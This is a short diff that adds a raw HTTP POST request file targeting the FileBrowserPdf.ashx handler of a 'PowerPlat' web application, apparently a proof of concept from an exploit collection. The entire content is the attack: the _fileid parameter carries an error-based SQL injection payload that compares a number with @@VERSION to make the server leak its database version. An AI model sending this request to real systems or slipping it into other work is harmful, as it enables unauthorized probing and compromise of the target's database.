@@ -1,0 +1,4 @@
+POST /PowerPlat/Control/FileBrowserPdf.ashx HTTP/1.1
+Host: 
+
+_fileid=1'and 1<@@VERSION--
